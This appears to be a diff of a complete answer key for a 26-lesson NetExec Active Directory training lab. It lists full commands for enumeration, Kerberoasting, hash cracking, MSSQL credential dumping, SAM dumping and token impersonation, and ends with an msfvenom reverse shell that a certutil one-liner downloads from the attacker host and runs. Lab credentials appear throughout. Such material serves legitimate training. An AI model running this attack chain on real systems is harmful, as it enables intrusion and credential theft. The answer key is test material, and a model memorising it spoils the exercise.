@@ -1,70 +1,234 @@
-HAL - NetExec (JHT) - Answer Key
-Lab dates: 2026-12-30 (lessons 1-20 + LSA) and 2026-12-31 (live lessons 21-26)
+HAL - NetExec (JHT) - Complete Answer Key
+Lab dates: 2026-12-30 (lessons 1-20 and first LSA capture) and 2026-12-31 (live lessons 21-26)
 Domain: netexec.lab
+Scope: isolated, authorized JHT training lab only
 
-QUESTION -> ANSWER
-==================
+HOW TO USE THIS KEY
+===================
+
+- Part 1 contains the seven formal quiz questions.
+- Part 2 contains the quick index for all 26 lessons.
+- Part 3 contains the detailed lesson-by-lesson answers with sources and evidence.
+- Lessons 1-5 are orientation and setup. They have no scored answer, but their key facts are listed so the key covers the full course.
+- Lessons 11-12 are tool and network setup. Lesson 12 was deliberately skipped because the lab DNS already worked; the checked result is recorded below.
+- All credentials, hashes, and BloodHound data belong to the disposable JHT lab and must not be reused outside it.
+
+PART 1 - FORMAL QUIZ ANSWERS
+============================
 
 1. Which user is Kerberoastable?
    ANSWER: sqlsvc
-   SOURCE: BloodHound export users.json: SQLSVC@NETEXEC.LAB has SPN MSSQLSvc/fs01.netexec.lab:1433; nxc --kerberoasting returned one record for sqlsvc.
+   SOURCE: BloodHound users.json shows SQLSVC@NETEXEC.LAB with SPN MSSQLSvc/fs01.netexec.lab:1433. NetExec Kerberoasting returned one record for sqlsvc and skipped the disabled krbtgt account.
+   EVIDENCE: evidence/03-kerberoasting-and-mssql/kerberoast-and-crack.txt; evidence/03-kerberoasting-and-mssql/kerberoastable.txt; evidence/02-bloodhound/bloodhound-collection.txt
 
 2. What is the cracked plaintext password?
    ANSWER: letme1n
-   SOURCE: hashcat -m 13100 against the sqlsvc TGS-REP hash; evidence/03-kerberoasting-and-mssql/kerberoast-and-crack.txt.
+   SOURCE: Hashcat mode 13100 (Kerberos 5 TGS-REP etype 23) against the sqlsvc TGS-REP hash. John with the krb5tgs format and the lab 10k wordlist produces the same plaintext.
+   EVIDENCE: evidence/03-kerberoasting-and-mssql/kerberoast-and-crack.txt
 
 3. What is the non-default interesting database?
    ANSWER: users
-   SOURCE: enum_db output in evidence/03-kerberoasting-and-mssql/mssql.txt.
+   SOURCE: Impacket enum_db listed master, tempdb, model, msdb, and users. The application database is users.
+   EVIDENCE: evidence/03-kerberoasting-and-mssql/mssql.txt
 
 4. What is the table inside that database?
    ANSWER: credentials
-   SOURCE: SELECT name FROM sys.tables in the users database; evidence/03-kerberoasting-and-mssql/mssql.txt.
+   SOURCE: SELECT name FROM sys.tables in the users database returned credentials.
+   EVIDENCE: evidence/03-kerberoasting-and-mssql/mssql.txt
 
 5. What is the newly compromised user?
    ANSWER: benjaminm
-   SOURCE: SELECT * FROM credentials returned benjaminm / w5gzI6&xx%aBqZC^GZ; evidence/03-kerberoasting-and-mssql/mssql.txt.
+   SOURCE: SELECT * FROM credentials returned the row benjaminm / w5gzI6&xx%aBqZC^GZ.
+   EVIDENCE: evidence/03-kerberoasting-and-mssql/mssql.txt
 
 6. What domain group does the newly compromised user belong to?
    ANSWER: FSAdmins
-   SOURCE: LDAP memberOf query and BloodHound groups.json; evidence/04-fs01/ldap-memberships.txt.
+   SOURCE: LDAP memberOf for benjaminm returned CN=FSAdmins,CN=Users,DC=netexec,DC=lab. BloodHound groups.json confirms BENJAMINM@NETEXEC.LAB is in FSADMINS@NETEXEC.LAB.
+   EVIDENCE: evidence/04-fs01/ldap-memberships.txt; evidence/02-bloodhound/bloodhound-collection.txt
 
 7. What is the username of the logged in user from the domain controller?
    ANSWER: johna
-   SOURCE: live `nxc smb 10.1.131.22 ... --loggedon-users` returned `NETEXEC\johna  logon_server: DC01`; live `--qwinsta` returned `RDP-Tcp#0  NETEXEC\johna  2  10.1.91.233  Active`; `-M impersonate` listed High-integrity token ID 7 `NETEXEC/johna`, and `-o TOKEN=7 EXEC=whoami` returned `netexec\johna`. Corroborated by FS01 LSA cached DCC2 for johna, LDAP/BloodHound Domain Admins membership, and SMB description "John Admin".
-   EVIDENCE: evidence/05-impersonation/live-johna-logon.txt and evidence/06-continuation/impersonate-whoami.txt.
-   NOTE: an earlier capture (before the RDP session appeared) showed only FS01$ and is kept at evidence/05-impersonation/loggedon-and-qwinsta.txt. The DCC2 hash did not crack in 10k/200k/1M wordlist tests; no plaintext johna password was recovered or needed.
+   SOURCE: Live nxc smb 10.1.131.22 --loggedon-users returned NETEXEC\johna with logon_server: DC01. Live --qwinsta returned RDP-Tcp#0, NETEXEC\johna, session ID 2, IPv4 10.1.91.233, state Active. The impersonate module listed High-integrity primary token ID 7 for NETEXEC/johna, and -o TOKEN=7 EXEC=whoami returned netexec\johna. Corroborated by FS01 LSA cached DCC2 for johna, LDAP and BloodHound Domain Admins membership, and the SMB description "John Admin".
+   EVIDENCE: evidence/05-impersonation/live-johna-logon.txt; evidence/06-continuation/impersonate-whoami.txt; evidence/05-impersonation/lsa-dpapi.txt; evidence/04-fs01/ldap-memberships.txt
+   NOTE: An earlier capture, taken before the RDP session appeared, showed only NETEXEC\FS01$ and is retained at evidence/05-impersonation/loggedon-and-qwinsta.txt. The johna DCC2 hash did not crack in the 10k, 200k, or 1M wordlist tests; no plaintext johna password was recovered or needed.
 
-LESSONS 22-26 — LIVE CONTINUATION ANSWERS
-=========================================
-8. Reverse-shell payload:
-   windows/x64/shell_reverse_tcp, LHOST=10.200.154.2, LPORT=4444
-   msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.200.154.2 LPORT=4444 -f exe -o /tmp/hal-shell.exe
-   Result: /tmp/hal-shell.exe (7,680 bytes), SHA-256 d5fa3e095eedb94a065c17c95e0cafd597d27a95fc564f11ff8035ff433eca02
+PART 2 - QUICK INDEX FOR ALL 26 LESSONS
+=======================================
 
-9. Metasploit listener:
-   exploit/multi/handler with payload windows/x64/shell_reverse_tcp, LHOST 10.200.154.2, LPORT 4444, ExitOnSession false
-   Evidence: evidence/06-continuation/handler.rc and metasploit-callback.txt
+Lesson 1  - Introduction: orientation only; no scored answer.
+Lesson 2  - JHT Support: orientation only; no lab action or scored answer.
+Lesson 3  - NetExec Overview: tool background only; no scored answer.
+Lesson 4  - Lab Virtual Machines: Kali 10.200.154.2, DC01 10.1.91.233, FS01 10.1.131.22, SQL01 10.1.175.26; domain netexec.lab; no scored answer.
+Lesson 5  - VM Control Panel: lab start/stop only; no scored answer.
+Lesson 6  - Enumerating Hosts: DC01 10.1.91.233 (DC, signing True, SMBv1 False); FS01 10.1.131.22 (signing False, SMBv1 False); SQL01 10.1.175.26 (Windows Server 2016, signing False, SMBv1 True); all in netexec.lab.
+Lesson 7  - Finding SMB Shares: null share enumeration denied with STATUS_ACCESS_DENIED; FS01 shares are ADMIN$, C$, Everyone (READ), IPC$ (READ), Secret (READ,WRITE).
+Lesson 8  - Dumping Share Contents: Everyone is empty; Secret contains note.txt (39 bytes) with "Remember to unmount the secret share!".
+Lesson 9  - Finding Users: 26 users enumerated; johnh description leaks password plzsubscribe; johna description is "John Admin"; password policy has no minimum length, no complexity, and no lockout threshold.
+Lesson 10 - Validating Credentials: johnh:plzsubscribe is valid on DC01; no Pwn3d! marker, so not local admin on DC01.
+Lesson 11 - Starting BloodHound: BloodHound CE at http://localhost:8080; login bloodhound-admin / bloodhound-password; no data before import.
+Lesson 12 - Setting up DNS: skipped because DNS already worked; only DC01 (10.1.91.233) has TCP 53 open; BloodHound collection used --dns-server 10.1.91.233.
+Lesson 13 - BloodHound Loot via NetExec: collection completed; ZIP contains 33 certificate templates and 1 Enterprise CA.
+Lesson 14 - Finding Kerberoastable Users: sqlsvc, with SPN MSSQLSvc/fs01.netexec.lab:1433; krbtgt is disabled and skipped.
+Lesson 15 - Kerberoasting with NetExec: requested the RC4 TGS-REP hash for sqlsvc; one record returned.
+Lesson 16 - Cracking the Hash: sqlsvc:letme1n, cracked with Hashcat mode 13100.
+Lesson 17 - Accessing the Database: SQL01 at 10.1.175.26:1433, SQL Server 2022 RTM 16.0.1000; sqlsvc:letme1n is valid.
+Lesson 18 - Dumping Data: database users; table credentials; row benjaminm / w5gzI6&xx%aBqZC^GZ.
+Lesson 19 - Revisiting BloodHound: benjaminm is in FSAdmins; johna and Administrator are in Domain Admins.
+Lesson 20 - Owning FS01: benjaminm is a local administrator on FS01 (Pwn3d!); local Administrators contains Administrator, NETEXEC\Domain Admins, and NETEXEC\FSAdmins; 4 SAM hashes dumped.
+Lesson 21 - Impersonating an Admin: answer johna, logged on from DC01 10.1.91.233; RDP session ID 2; High-integrity token ID 7; impersonated whoami returned netexec\johna.
+Lesson 22 - Reverse Shell Payload Setup: windows/x64/shell_reverse_tcp, LHOST 10.200.154.2, LPORT 4444, /tmp/hal-shell.exe, 7,680 bytes, SHA-256 d5fa3e095eedb94a065c17c95e0cafd597d27a95fc564f11ff8035ff433eca02.
+Lesson 23 - Metasploit Listener Setup: exploit/multi/handler with windows/x64/shell_reverse_tcp, LHOST 10.200.154.2, LPORT 4444, ExitOnSession false.
+Lesson 24 - Hosting Our Payload: HTTP server on port 8080; FS01 downloaded http://10.200.154.2:8080/hal-shell.exe to C:\Windows\Temp\hal-shell.exe; triggered through impersonated token 7.
+Lesson 25 - Getting our Callback: Metasploit session 1, shell x64/windows, from 10.1.131.22:50012; banner Windows 10.0.17763.5458; whoami netexec\johna; hostname fs01; groups include NETEXEC\Domain Admins and BUILTIN\Administrators; High integrity.
+Lesson 26 - You win!: objective complete; Domain Admin shell on FS01 as netexec\johna. No separate flag was captured beyond the callback and system proof.
 
-10. Hosting:
-    python3 -m http.server 8080 --directory /tmp (served http://10.200.154.2:8080/hal-shell.exe)
-    Trigger as johna via `-M impersonate -o TOKEN=7` and certutil download to C:\Windows\Temp\hal-shell.exe.
-    HTTP log: GET /hal-shell.exe from 10.1.131.22 (evidence/06-continuation/http-server.log)
+PART 3 - DETAILED LESSON-BY-LESSON ANSWERS
+==========================================
 
-11. Callback:
-    `[*] Command shell session 1 opened (10.200.154.2:4444 -> 10.1.131.22:50012)`
-    `whoami` -> netexec\johna
-    `hostname` -> fs01
+LESSON 1 - Introduction
+- ANSWER: Orientation only. No scored answer.
+- KEY FACT: The lab is the JHT HAL - NetExec hack-along with 26 sidebar lessons.
+- EVIDENCE: WALKTHROUGH.md, Lesson 1-5.
 
-12. Win:
-    Session 1 (10.1.131.22) runs as netexec\johna with NETEXEC\Domain Admins and BUILTIN\Administrators membership and High Mandatory Level.
-    Evidence: evidence/06-continuation/metasploit-callback.txt
+LESSON 2 - JHT Support
+- ANSWER: Orientation only. No lab action and no scored answer.
+- KEY FACT: Support and lab-use guidance are administrative material.
+- EVIDENCE: WALKTHROUGH.md, Lesson 1-5.
 
-STATUS
-======
-Lessons 1-26: COMPLETE (live proof captured for lessons 21-26 on 2026-12-31).
-Cleanup: payload deletion was issued via impersonated token but confirmation was not captured before the lab link dropped; reset/tear down the disposable VMs to guarantee removal.
+LESSON 3 - NetExec Overview
+- ANSWER: Tool background only. No scored answer.
+- KEY FACT: NetExec is the network service enumeration and exploitation tool used throughout the lab.
+- EVIDENCE: WALKTHROUGH.md, Lesson 1-5; README.md, References.
+
+LESSON 4 - Lab Virtual Machines
+- ANSWER: The lab uses Kali, DC01, FS01, and SQL01 in the netexec.lab domain. No scored answer.
+- KEY FACTS: Kali VPN 10.200.154.2; DC01 10.1.91.233; FS01 10.1.131.22; SQL01 10.1.175.26. ADCS01 (adcs01.netexec.lab) was later identified from BloodHound data.
+- EVIDENCE: README.md, Hosts; WALKTHROUGH.md, Environment; evidence/01-orientation-and-enumeration/hosts-and-shares.txt.
+
+LESSON 5 - VM Control Panel
+- ANSWER: Start, stop, and reset the disposable lab VMs from the JHT control panel. No scored answer.
+- KEY FACT: After restarting, wait for Active Directory and all services to settle before retrying enumeration.
+- EVIDENCE: WALKTHROUGH.md, Lesson 1-5 and Troubleshooting.
+
+LESSON 6 - Enumerating Hosts
+- ANSWER: Three SMB hosts were identified in domain netexec.lab:
+  DC01  10.1.91.233   signing:True   SMBv1:False   DC:True
+  FS01  10.1.131.22   signing:False  SMBv1:False
+  SQL01 10.1.175.26   Windows Server 2016 Datacenter, signing:False, SMBv1:True
+- SOURCE: nxc smb 10.1.91.233 10.1.131.22 10.1.175.26
+- EVIDENCE: evidence/01-orientation-and-enumeration/hosts-and-shares.txt
+
+LESSON 7 - Finding SMB Shares
+- ANSWER: Null-authentication share enumeration was denied on both DC01 and FS01 with STATUS_ACCESS_DENIED. With johnh:plzsubscribe, FS01 returned ADMIN$, C$, Everyone (READ), IPC$ (READ), and Secret (READ,WRITE).
+- SOURCE: nxc smb <host> -u '' -p '' --shares; nxc smb 10.1.131.22 -u johnh -p plzsubscribe --shares
+- EVIDENCE: evidence/01-orientation-and-enumeration/hosts-and-shares.txt; evidence/01-orientation-and-enumeration/users-policy-shares.txt
+
+LESSON 8 - Dumping Share Contents
+- ANSWER: Everyone was empty. Secret contained note.txt (39 bytes) with the text "Remember to unmount the secret share!". The note was a cleanup hint, not a credential.
+- SOURCE: nxc smb 10.1.131.22 -u johnh -p plzsubscribe --share Everyone --dir; --share Secret --dir; --share Secret --get-file note.txt /tmp/note.txt
+- EVIDENCE: evidence/01-orientation-and-enumeration/share-contents.txt; evidence/01-orientation-and-enumeration/secret-note.txt
+
+LESSON 9 - Finding Users
+- ANSWER: 26 users were enumerated. The johnh description leaks the password plzsubscribe. The johna description is "John Admin". The password policy has no minimum length, no complexity, and no account lockout threshold.
+- SOURCE: nxc smb 10.1.91.233 -u '' -p '' --users; nxc smb 10.1.91.233 -u '' -p '' --pass-pol
+- EVIDENCE: evidence/01-orientation-and-enumeration/users-policy-shares.txt
+
+LESSON 10 - Validating Credentials
+- ANSWER: johnh:plzsubscribe is valid on DC01. The result did not include Pwn3d!, so johnh is a domain user but not a local administrator on DC01.
+- SOURCE: nxc smb 10.1.91.233 -u johnh -p plzsubscribe
+- EVIDENCE: evidence/01-orientation-and-enumeration/users-policy-shares.txt
+
+LESSON 11 - Starting BloodHound
+- ANSWER: BloodHound Community Edition is available at http://localhost:8080. The walkthrough login is bloodhound-admin / bloodhound-password. Before importing loot, the interface shows no data.
+- SOURCE: Pre-running BloodHound CE service in the lab.
+- EVIDENCE: WALKTHROUGH.md, Lesson 11.
+
+LESSON 12 - Setting up DNS
+- ANSWER: No DNS change was needed; the lab DNS already resolved netexec.lab. Only DC01 10.1.91.233 has TCP 53 open. NetExec BloodHound collection used --dns-server 10.1.91.233.
+- SOURCE: nmap -Pn -p 53 10.1.91.233 10.1.131.22 10.1.175.26 --open; the lesson's /etc/resolv.conf edit was skipped.
+- EVIDENCE: WALKTHROUGH.md, Lesson 12; evidence/02-bloodhound/bloodhound-collection.txt
+
+LESSON 13 - BloodHound Loot via NetExec
+- ANSWER: Collection completed and produced a BloodHound-compatible ZIP. The ADCS data contains 33 certificate templates and 1 Enterprise CA (NETEXEC-ADCS01-CA@NETEXEC.LAB). This count is not itself a vulnerability.
+- SOURCE: nxc ldap 10.1.91.233 -u johnh -p plzsubscribe --bloodhound --collection All --dns-server 10.1.91.233
+- EVIDENCE: evidence/02-bloodhound/bloodhound-collection.txt; evidence/02-bloodhound/DC01_10.1.91.233_2026-12-30_112716_bloodhound.zip; evidence/06-continuation/adcs-offline-review.txt
+
+LESSON 14 - Finding Kerberoastable Users
+- ANSWER: sqlsvc. Its SPN is MSSQLSvc/fs01.netexec.lab:1433. The built-in krbtgt account has an SPN but is disabled and is skipped.
+- SOURCE: BloodHound users.json and SPN review.
+- EVIDENCE: evidence/02-bloodhound/DC01_10.1.91.233_2026-12-30_112716_bloodhound.zip; evidence/03-kerberoasting-and-mssql/kerberoast-and-crack.txt
+
+LESSON 15 - Kerberoasting with NetExec
+- ANSWER: NetExec requested the TGS-REP for sqlsvc, skipped disabled krbtgt, returned one record, and produced an RC4 Hashcat mode 13100 hash beginning $krb5tgs$23$*sqlsvc$NETEXEC.LAB$.
+- SOURCE: nxc ldap 10.1.91.233 -u johnh -p plzsubscribe --kerberoasting ./kerberoastable.txt
+- EVIDENCE: evidence/03-kerberoasting-and-mssql/kerberoast-and-crack.txt; evidence/03-kerberoasting-and-mssql/kerberoastable.txt; evidence/artifacts/kerberoastable.txt
+
+LESSON 16 - Cracking the Hash
+- ANSWER: letme1n, giving the credential sqlsvc:letme1n. Hashcat mode 13100 with rockyou.txt; John krb5tgs with the 10k common-password list produces the same plaintext.
+- SOURCE: hashcat -m 13100 --potfile-disable --quiet evidence/03-kerberoasting-and-mssql/kerberoastable.txt /usr/share/wordlists/rockyou.txt
+- EVIDENCE: evidence/03-kerberoasting-and-mssql/kerberoast-and-crack.txt
+
+LESSON 17 - Accessing the Database
+- ANSWER: SQL01 at 10.1.175.26:1433 is reachable and accepts netexec.lab\sqlsvc:letme1n. The banner reports Windows Server 2016 Build 14393 and SQL Server 2022 RTM 16.0.1000. FS01 at 10.1.131.22 is not the MSSQL endpoint.
+- SOURCE: nxc mssql 10.1.175.26 -u sqlsvc -p letme1n; impacket-mssqlclient netexec.lab/sqlsvc:letme1n@10.1.175.26 -windows-auth
+- EVIDENCE: evidence/03-kerberoasting-and-mssql/mssql.txt
+
+LESSON 18 - Dumping Data
+- ANSWER: The non-default database is users. Its table is credentials. The table contains benjaminm / w5gzI6&xx%aBqZC^GZ.
+- SOURCE: enum_db; use users; SELECT name FROM sys.tables; SELECT * FROM credentials;
+- EVIDENCE: evidence/03-kerberoasting-and-mssql/mssql.txt
+
+LESSON 19 - Revisiting BloodHound
+- ANSWER: benjaminm belongs to the domain group FSAdmins. johna and Administrator belong to Domain Admins.
+- SOURCE: LDAP memberOf queries and BloodHound groups.json.
+- EVIDENCE: evidence/04-fs01/ldap-memberships.txt; evidence/02-bloodhound/bloodhound-collection.txt
+
+LESSON 20 - Owning FS01
+- ANSWER: benjaminm:w5gzI6&xx%aBqZC^GZ is valid on FS01 and is marked Pwn3d!, proving local administrator access. FS01 local Administrators contains Administrator, NETEXEC\Domain Admins, and NETEXEC\FSAdmins. Four local SAM hashes were dumped: Administrator, Guest, DefaultAccount, and WDAGUtilityAccount.
+- SOURCE: nxc smb 10.1.131.22 -u benjaminm -p 'w5gzI6&xx%aBqZC^GZ' -X 'net localgroup Administrators'; --sam
+- EVIDENCE: evidence/04-fs01/fs01-foothold.txt
+
+LESSON 21 - Impersonating an Admin
+- ANSWER: johna. The live FS01 checks showed NETEXEC\johna logged on with logon_server DC01, RDP session ID 2 from 10.1.91.233, and a High-integrity primary token with ID 7. Impersonating token 7 returned netexec\johna from whoami.
+- SOURCE: nxc smb 10.1.131.22 -u benjaminm -p 'w5gzI6&xx%aBqZC^GZ' --loggedon-users; --qwinsta; -M impersonate; -M impersonate -o 'TOKEN=7' 'EXEC=whoami'
+- EVIDENCE: evidence/05-impersonation/live-johna-logon.txt; evidence/06-continuation/impersonate-whoami.txt; evidence/05-impersonation/lsa-dpapi.txt; evidence/04-fs01/ldap-memberships.txt
+- NOTE: The earlier blocked capture at evidence/05-impersonation/loggedon-and-qwinsta.txt remains accurate for its timestamp: before the RDP session appeared, only NETEXEC\FS01$ was listed. The johna DCC2 hash was present but did not crack. The supported syntax in NetExec 1.6.0 is -M impersonate -o 'TOKEN=7' 'EXEC=<command>'; --impersonate is not a core SMB flag in this build. -M schtask_as -o 'USER=johna' 'CMD=<command>' is an alternative.
+
+LESSON 22 - Reverse Shell Payload Setup
+- ANSWER: Payload windows/x64/shell_reverse_tcp, LHOST 10.200.154.2, LPORT 4444, output /tmp/hal-shell.exe, final size 7,680 bytes, SHA-256 d5fa3e095eedb94a065c17c95e0cafd597d27a95fc564f11ff8035ff433eca02.
+- SOURCE: msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.200.154.2 LPORT=4444 -f exe -o /tmp/hal-shell.exe
+- EVIDENCE: evidence/06-continuation/payload-generation.txt; evidence/06-continuation/hal-shell.exe
+
+LESSON 23 - Metasploit Listener Setup
+- ANSWER: exploit/multi/handler with payload windows/x64/shell_reverse_tcp, LHOST 10.200.154.2, LPORT 4444, ExitOnSession false. The handler started on 10.200.154.2:4444.
+- SOURCE: msfconsole -q -r /tmp/hal-handler2.rc; resource script at evidence/06-continuation/handler.rc
+- EVIDENCE: evidence/06-continuation/handler.rc; evidence/06-continuation/metasploit-callback.txt
+
+LESSON 24 - Hosting Our Payload
+- ANSWER: Python HTTP server on port 8080 serving /tmp. FS01 (10.1.131.22) requested GET /hal-shell.exe and saved it to C:\Windows\Temp\hal-shell.exe. The download and execution were triggered as NETEXEC/johna through -M impersonate with TOKEN=7.
+- SOURCE: python3 -m http.server 8080 --directory /tmp; nxc smb 10.1.131.22 -u benjaminm -p 'w5gzI6&xx%aBqZC^GZ' -M impersonate -o 'TOKEN=7' 'EXEC=cmd.exe /c certutil -urlcache -split -f http://10.200.154.2:8080/hal-shell.exe C:\Windows\Temp\hal-shell.exe & C:\Windows\Temp\hal-shell.exe'
+- EVIDENCE: evidence/06-continuation/http-server.log; evidence/06-continuation/trigger-callback.txt; evidence/06-continuation/download-payload.txt
+
+LESSON 25 - Getting our Callback
+- ANSWER: Metasploit opened Command shell session 1 as shell x64/windows from 10.1.131.22:50012 at 10.200.154.2:4444. The shell banner was Microsoft Windows 10.0.17763.5458. whoami returned netexec\johna; hostname returned fs01. Groups included NETEXEC\Domain Admins and BUILTIN\Administrators, with Mandatory Label\High Mandatory Level.
+- SOURCE: Metasploit handler session list and sessions -i 1 -c "whoami & hostname & whoami /groups"
+- EVIDENCE: evidence/06-continuation/metasploit-callback.txt
+
+LESSON 26 - You win!
+- ANSWER: Objective complete. The callback is a High-integrity Domain Admin shell on FS01 as netexec\johna. No separate flag was captured beyond the callback, whoami, hostname, group, and integrity proof.
+- SOURCE: Final proof from lesson 25 and the Metasploit session.
+- EVIDENCE: evidence/06-continuation/metasploit-callback.txt
+
+STATUS AND CLEANUP
+==================
+
+Lessons 1-26: COMPLETE. Live proof for lessons 21-26 was captured on 2026-12-31.
+
+Cleanup: Payload deletion was issued via the impersonated token, but confirmation was not captured before the lab link dropped. Reset or tear down the disposable VMs to guarantee removal of C:\Windows\Temp\hal-shell.exe.
+
+ADCS: 33 templates and 1 Enterprise CA were reviewed offline. No ESC path was confirmed. Certipy was not executed live.
 
 PUBLIC-REPOSITORY NOTE
 ======================
+
 All credentials, hashes, and BloodHound data are from an isolated JHT training lab and are published only for walkthrough documentation. Do not reuse them outside the lab.
